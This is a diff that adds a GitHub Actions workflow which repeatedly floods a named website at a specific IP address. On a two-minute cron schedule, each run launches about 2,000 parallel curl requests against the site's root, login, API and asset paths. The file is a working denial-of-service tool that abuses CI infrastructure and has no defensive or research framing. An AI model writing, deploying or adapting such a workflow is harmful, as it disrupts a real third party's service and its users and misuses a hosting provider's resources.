@@ -1,0 +1,25 @@
+name: Attack easyenglishzone.com (IP)
+
+on:
+  schedule:
+    - cron: '*/2 * * * *'
+  workflow_dispatch:
+
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Install curl
+        run: sudo apt-get update && sudo apt-get install -y curl
+
+      - name: Run attack
+        run: |
+          echo "🚀 Starting attack on IP 54.149.79.189 (Host: easyenglishzone.com)"
+          for i in {1..500}; do
+            curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/" || true &
+            curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/login" || true &
+            curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/api" || true &
+            curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/assets" || true &
+          done
+          wait
+          echo "✅ Attack wave completed."
